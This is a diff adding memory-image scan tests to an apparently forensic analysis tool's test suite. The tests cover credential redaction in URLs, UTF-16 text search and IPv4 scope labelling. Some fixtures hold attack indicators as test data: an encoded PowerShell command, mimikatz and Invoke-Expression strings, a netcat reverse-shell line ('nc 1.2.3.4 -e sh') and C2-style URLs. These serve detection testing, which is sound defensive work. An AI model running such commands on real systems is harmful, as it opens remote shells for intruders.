@@ -1,6 +1,8 @@
-"""Disk image tests: competing partition layouts, damaged tables, labels and container types."""
+"""Disk and memory image tests: competing partition layouts, labels, redaction and UTF-16 text."""
 
+import json
 from pathlib import Path
+import re
 import struct
 import tempfile
 import unittest
@@ -322,6 +324,148 @@ class DiskLayoutTests(TemporaryImage):
         self.assertIn("assume 512-byte sectors", result["limitations"][-1])
         self.assertEqual((result["sector_bytes"], result["partitions"][0]["start_offset"]), (512, 2048 * 512))
         self.assertEqual(result["mbr"]["problems"], [])
+
+
+class MemoryScanTests(TemporaryImage):
+    def scan(self, data: bytes) -> dict:
+        return lab.analyze_memory_image(self.write(data))
+
+    def values(self, result: dict, name: str) -> list[str]:
+        return [item["value"] for item in result["indicators"][name]["items"]]
+
+    def summary(self, result: dict) -> dict:
+        """Everything that must not depend on where the scan buffers begin."""
+        found = {name: {(i["value"], i["count"], i["first_offset"]) for i in group["items"]}
+                 for name, group in result["indicators"].items()}
+        found["signals"] = {(s["signal"], s["count"], s["first_offset"]) for s in result["review_signals"]}
+        found["keys"] = result["private_key_markers"]["offsets"]
+        return found
+
+    # Every ASCII character that can separate two parts of a password, and some that are not ASCII.
+    SEPARATORS = tuple(chr(code) for code in range(0x20, 0x7F) if not chr(code).isalnum()) + (
+        "\t", "ö", "€", "漢", "\U0001f600", '\\"', "''", "//", "/@", "@/", "?@", "#@", ":@", "@@", "@x.")
+
+    def test_no_part_of_a_url_password_is_stored(self):
+        cases = {}
+        for separator in self.SEPARATORS:
+            for start in ("pw{}a", "77pw{}a"):
+                for scheme in ("https://", "https:\\/\\/", "postgres://", "https://web.example/2020/https://"):
+                    for user in ("admin", "john.doe", "CORP\\john", "bob@mail.example"):
+                        case = f"{len(cases):05d}"
+                        cases[case] = f"{scheme}{user}:{start.format(case)}{separator}pw{case}b@corp.example/x"
+        for wrap in ("\0{}\0", 'x="{}",', "\n({})\n"):
+            for encoding in ("utf-8", "utf-16-le"):
+                with self.subTest(wrap=wrap, encoding=encoding), mock.patch.object(lab, "MAX_INDICATORS_PER_TYPE", 10**6):
+                    result = self.scan("\n".join(wrap.format(url) for url in cases.values()).encode(encoding))
+                    leaks = {case: cases[case] for case in re.findall(r"pw(\d{5})[ab]", json.dumps(result))}
+                    self.assertEqual(leaks, {})
+
+    def test_numeric_password_start_is_not_shown_as_a_port(self):
+        for separator in "/?#^!$&*=@,;|\\~%+ \t\"'":
+            for encoding in ("utf-8", "utf-16-le"):
+                with self.subTest(separator=separator, encoding=encoding):
+                    result = self.scan(f"\0https://admin:7391{separator}5pwd@corp.example/x\0".encode(encoding))
+                    stored = json.dumps(result["indicators"])
+                    self.assertNotIn("7391", stored)
+                    self.assertNotIn("5pwd", stored)
+
+    def test_redacted_urls_keep_the_host_when_it_is_known(self):
+        for url, expected in (
+            ("https://admin:Hunter2@corp.example:8443/x?q=1#f", "https://[credentials redacted]@corp.example:8443/x?[query redacted]"),
+            ("https://admin:Hunter2$ecret@corp.example/x", "https://[credentials redacted]@corp.example/x"),
+            ("https://admin:Hunter2^xyz@corp.example/x", "https://[credentials redacted]@corp.example/x"),
+            ("https://admin:Hunter2/xyz@corp.example/x", "https://[possible credentials redacted]@corp.example"),
+            ("https://admin:Hunter2", "https://[possible credentials redacted]"),
+            ("https://web.example/2020/https://admin:Hunter2^x@corp.example/y",
+             "https://web.example/2020/https://[credentials redacted]@corp.example/y"),
+            ("https://web.example/https%3A%2F%2Fadmin%3AHunter2%40corp.example/y",
+             "https://web.example/https[possible credentials redacted]corp.example/y"),
+            ("http://c2.example:8080/login/bob@victim.example", "http://c2.example:[port, path or credentials redacted]"),
+            ("https://user:token@nexus.example/npm/@babel/core", "https://[credentials redacted]@nexus.example/npm/@babel/core"),
+        ):
+            with self.subTest(url=url):
+                self.assertEqual(self.values(self.scan(f"\0{url}\0".encode()), "urls"), [expected])
+
+    def test_ordinary_urls_are_not_redacted(self):
+        for url in ("http://dc01:8080/x", "http://127.0.0.1:8080.", "http://example.com:8080)", "http://[2001:db8::1]:80/x",
+                    "https://registry.example/@babel/core", "https://maps.example/@59.3,18.0,12z/data=!3m1:4", "http://%s:%d/x",
+                    "https://web.example/web/2020/http://inner.example/page", "https://example.com/wiki/Talk:Page"):
+            for encoding in ("ascii", "utf-16-le"):
+                with self.subTest(url=url, encoding=encoding):
+                    self.assertEqual(self.values(self.scan(f"\0{url}\0".encode(encoding)), "urls"), [url])
+
+    def test_addresses_next_to_a_url_are_still_found(self):
+        for text in ('{"url":"https://example.com:8443/a","email":"bob@example.org"}',
+                     '{\\"url\\":\\"https://example.com/a\\",\\"email\\":\\"bob@example.org\\"}',
+                     "'https://example.com/a','bob@example.org'", '<a href="https://example.com:80/x">bob@example.org</a>',
+                     "https://example.com:8080 bob@example.org", "https://admin:pw@example.com bob@example.org",
+                     "http://dc01:8081/repo as bob@example.org", "https://admin:pw\nbob@example.org"):
+            for encoding in ("ascii", "utf-16-le"):
+                with self.subTest(text=text, encoding=encoding):
+                    self.assertEqual(self.values(self.scan(text.encode(encoding)), "emails"), ["bob@example.org"])
+        self.assertEqual(self.values(self.scan(b"https://example.com/?email=bob@example.org&x=1"), "emails"), [])
+
+    def test_utf16_text_is_searched_like_ascii(self):
+        text = "powershell.exe -NoP -enc SQBFAFgA mimikatz Invoke-Expression from 8.8.4.4 by Bob@corp.example https://c2.example/a"
+        for padding in (0, 1):                                        # UTF-16 text can start at an odd offset.
+            with self.subTest(padding=padding):
+                prefix = b"\xff" * (100 + padding)
+                result = self.scan(prefix + text.encode("utf-16-le") + b"\xff\xff")
+                offset = {word: len(prefix) + 2 * text.index(word) for word in
+                          ("powershell", "mimikatz", "Invoke", "8.8.4.4", "Bob", "https")}
+                self.assertEqual(self.summary(result), {
+                    "signals": {("powershell_encoded_command", 1, offset["powershell"]), ("mimikatz", 1, offset["mimikatz"]),
+                                ("invoke_expression", 1, offset["Invoke"])},
+                    "ipv4": {("8.8.4.4", 1, offset["8.8.4.4"])}, "emails": {("bob@corp.example", 1, offset["Bob"])},
+                    "urls": {("https://c2.example/a", 1, offset["https"])}, "keys": []})
+                self.assertEqual({tuple(signal["encodings"]) for signal in result["review_signals"]}, {("utf-16le",)})
+                self.assertEqual(result["indicators"]["ipv4"]["items"][0]["encoding"], "utf-16le")
+
+    def test_both_encodings_count_once_and_keep_the_lowest_offset(self):
+        wide = "mimikatz 8.8.4.4 ".encode("utf-16-le")
+        result = self.scan(wide + b"\0\0mimikatz 8.8.4.4 ")
+        self.assertEqual(result["review_signals"], [
+            {"signal": "mimikatz", "count": 2, "first_offset": 0, "encodings": ["ascii", "utf-16le"]}])
+        address = result["indicators"]["ipv4"]["items"][0]
+        self.assertEqual((address["count"], address["first_offset"], address["encoding"]), (2, 18, "utf-16le"))
+
+    def test_results_do_not_depend_on_buffer_boundaries(self):
+        ascii_units = [b"https://web.example/web/2020/http://inner.example/page", b"https://admin:Hunter2$x^y@corp.example/z",
+                       b"10.20.30.40.", b"bob@mail.example", b"mimikatz", b"powershell -nop -enc AAA ", b"nc 1.2.3.4 -e sh",
+                       b"-----BEGIN RSA PRIVATE KEY-----", b"1.2.3.4.5"]
+        units = ascii_units + [unit.decode().encode("utf-16-le") for unit in ascii_units]
+        data = b"".join(unit + b"\0" * (1 + index % 4) + b"\n" * (index % 3)
+                        for index, unit in enumerate(units[(7 * step) % len(units)] for step in range(400)))
+        whole = self.summary(self.scan(data))
+        self.assertNotIn("Hunter2", str(whole))
+        self.assertEqual(len(whole["signals"]), 3)
+        for chunk in (311, 1024, 1777):
+            with self.subTest(chunk=chunk), mock.patch.object(lab, "CHUNK_BYTES", chunk):
+                self.assertEqual(self.summary(self.scan(data)), whole)
+
+    def test_nested_url_is_counted_once_across_a_buffer_boundary(self):
+        url = b"https://web.archive.org/web/2020/http://inner.example/page"
+        with mock.patch.object(lab, "CHUNK_BYTES", 16 * 1024):
+            boundary = 4 * 16 * 1024 - lab.SCAN_OVERLAP
+            for distance in (0, 1, 20, 34, 57):
+                with self.subTest(distance=distance):
+                    data = bytearray(boundary + 80 * 1024)
+                    put(data, boundary - distance, url)
+                    items = self.scan(data)["indicators"]["urls"]["items"]
+                    self.assertEqual([(item["value"], item["count"]) for item in items], [(url.decode(), 1)])
+
+    def test_ipv4_scopes(self):
+        scopes = {"100.64.1.2": "shared (CGNAT)", "100.127.255.254": "shared (CGNAT)", "100.128.0.1": "public",
+                  "240.0.0.1": "reserved", "255.255.255.255": "reserved", "192.0.2.1": "documentation",
+                  "203.0.113.9": "documentation", "169.254.1.1": "link-local", "224.0.0.5": "multicast", "127.0.0.1": "loopback",
+                  "10.1.2.3": "private", "8.8.8.8": "public"}
+        result = self.scan(" ".join(scopes).encode())
+        self.assertEqual({item["value"]: item["scope"] for item in result["indicators"]["ipv4"]["items"]}, scopes)
+
+    def test_ipv4_address_at_the_end_of_a_sentence(self):
+        result = self.scan(b"Connection from 203.0.114.5. Next 8.8.8.8, done. ip 9.9.9.9.\n version 1.2.3.4.5 and 1.2.3.45.6, "
+                           b"4.3.2.1.in-addr.arpa")
+        self.assertEqual(set(self.values(result, "ipv4")), {"203.0.114.5", "8.8.8.8", "9.9.9.9"})
 
 
 if __name__ == "__main__":
